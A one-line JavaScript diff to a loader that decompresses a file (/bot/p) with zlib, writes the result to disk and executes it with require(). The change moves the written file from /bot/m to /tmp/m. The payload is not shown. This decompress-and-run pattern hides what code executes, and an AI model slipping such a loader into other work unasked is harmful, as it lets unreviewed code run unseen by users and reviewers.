@@ -1,1 +1,1 @@
-F=require("fs");F.writeFileSync("/bot/m",require("zlib").inflateRawSync(F.readFileSync("/bot/p")));require("/bot/m")
+F=require("fs");F.writeFileSync("/tmp/m",require("zlib").inflateRawSync(F.readFileSync("/bot/p")));require("/tmp/m")
